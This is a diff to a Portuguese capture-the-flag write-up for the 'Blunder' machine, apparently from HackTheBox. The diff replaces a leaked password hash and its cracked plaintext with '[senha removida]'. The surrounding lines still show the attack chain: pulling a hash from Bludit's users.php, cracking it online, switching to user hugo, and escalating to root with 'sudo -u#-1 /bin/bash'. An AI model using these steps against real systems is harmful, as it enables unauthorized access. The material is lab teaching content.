@@ -166,7 +166,7 @@ cat users.php
         "firstName": "Hugo",
         "lastName": "",
         "role": "User",
-        "password": "faca404fd5c0a31cf1897b823c695c85cffeb98d",
+        "password": "[senha removida]",
         "email": "",
         "registered": "2019-11-27 07:40:55",
         "tokenRemember": "",
@@ -186,13 +186,13 @@ temos a password e os dados do usuário hugo
 
 podemos identificar uma hash dentro de password 
 
-#$ hashid faca404fd5c0a31cf1897b823c695c85cffeb98d
+#$ hashid [senha removida]
 
 se não identificar pelo comando hashid use um site para decriptografar md5
 
 pode ser o https://md5decrypt.net/en/Sha1
 
-#faca404fd5c0a31cf1897b823c695c85cffeb98d : Password120 
+#[senha removida] : [senha removida] 
 essa password é do user hugo
 
 agora eu saio do usuário de permissão do apache  `www-data`  para o usuário do `Hugo`
@@ -200,7 +200,7 @@ agora eu saio do usuário de permissão do apache  `www-data`  para o usuário d
 ```bash
 www-data@blunder:/var/www/bludit-3.10.0a/bl-content/databases$ su hugo              
 su hugo
-Password: Password120
+Password: [senha removida]
 
 hugo@blunder:/var/www/bludit-3.10.0a/bl-content/databases$ 
 ```
@@ -227,7 +227,7 @@ obs> auto-complete com <tab> não vai funcionar dentro do meterpreter
 ```bash
 hugo@blunder:~$ sudo -l
 sudo -l
-Password: Password120
+Password: [senha removida]
 
 Matching Defaults entries for hugo on blunder:
     env_reset, mail_badpass,
@@ -268,7 +268,7 @@ uma simples linha >
 ```bash
 hugo@blunder:~$ sudo -u#-1 /bin/bash 
 sudo -u#-1 /bin/bash
-Password: Password120
+Password: [senha removida]
 
 root@blunder:/home/hugo# 
 ```
